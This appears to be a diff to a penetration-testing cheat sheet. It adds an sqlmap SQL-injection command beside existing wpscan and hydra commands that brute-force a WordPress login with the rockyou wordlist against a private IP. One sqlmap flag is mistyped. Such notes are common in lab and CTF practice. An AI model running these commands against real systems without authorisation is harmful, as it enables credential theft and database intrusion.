@@ -43,3 +43,8 @@ wpscan -u <IP>
 ```
 hydra -l admin -P /usr/share/wordlists/rockyou.txt <IP_ADDRESS> http-post-form "/wp-login.php:log=^USER^&pwd=^PASS^&submit=Submit:Incorrect"
 ```
+
+# sqlmap
+```
+sqlmap -v 3 -u 'http://192.168.1.105/dev/select.php?id=' -p id - -dbms=mysql --technique=B
+```
